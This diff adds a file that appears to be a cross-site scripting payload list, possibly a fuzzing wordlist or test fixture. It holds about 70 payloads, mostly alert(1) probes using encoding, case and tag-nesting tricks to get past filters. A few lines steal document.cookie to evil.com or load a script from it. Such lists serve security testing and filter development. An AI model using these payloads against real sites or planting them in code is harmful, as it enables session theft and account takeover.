@@ -1,0 +1,70 @@
+<script>alert(1)</script>
+<script>alert(document.cookie)</script>
+<ScRiPt>alert(1)</sCrIpT>
+<script src=//evil.com/x.js></script>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+</title><script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror="alert(1)">
+<img/src/onerror=alert(1)>
+<IMG SRC=x ONERROR=alert('XSS')>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<svg><script>alert(1)</script></svg>
+<body onload=alert(1)>
+<iframe src="javascript:alert(1)">
+<iframe srcdoc="<script>alert(1)</script>">
+<object data="javascript:alert(1)">
+<embed src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">
+<a href="javascript:alert(1)">click</a>
+<a href="jAvAsCrIpT:alert(1)">x</a>
+<a href="java&#x09;script:alert(1)">x</a>
+<a href="&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;alert(1)">x</a>
+<a href="javascript&colon;alert&lpar;1&rpar;">x</a>
+javascript:alert(1)
+javascript://%0aalert(1)
+JaVaScRiPt:alert(document.domain)
+vbscript:msgbox("xss")
+data:text/html,<script>alert(1)</script>
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+<details open ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+<select autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<marquee onstart=alert(1)>
+<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>
+<x contenteditable onblur=alert(1)>lose focus
+<div onpointerover=alert(1)>hover</div>
+<div style="width: expression(alert(1))">
+<div style="background:url(javascript:alert(1))">
+<style>@import 'javascript:alert(1)';</style>
+<link rel=stylesheet href="javascript:alert(1)">
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+<base href="javascript:alert(1)//">
+<form><button formaction=javascript:alert(1)>x</button></form>
+<isindex type=image src=1 onerror=alert(1)>
+" onmouseover="alert(1)
+' onfocus='alert(1)' autofocus x='
+" autofocus onfocus=alert(1) x="
+%3Cscript%3Ealert(1)%3C%2Fscript%3E
+%253Cscript%253Ealert(1)%253C%252Fscript%253E
+\u003cscript\u003ealert(1)\u003c/script\u003e
+&lt;script&gt;alert(1)&lt;/script&gt;
+<scr<script>ipt>alert(1)</script>
+<<script>alert(1);//<</script>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<a"/onclick=(confirm)()>click
+<img src=1 oNeRrOr=prompt`1`>
+＜script＞alert(1)＜/script＞
+<img src=x:alert(alt) onerror=eval(src) alt=0>
+<iframe/src="data:text/html,<svg onload=alert(1)>">
+<object data=data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMSk+>
+<svg><a xlink:href="javascript:alert(1)"><text x="20" y="20">x</text></a></svg>
+<script>fetch('https://evil.com/?c='+document.cookie)</script>
+<img src="x" onerror="this.src='https://evil.com/?'+document.cookie">
+<body background="javascript:alert(1)">
+<table background="javascript:alert(1)">
+<a href="  javascript:alert(1)">x</a>
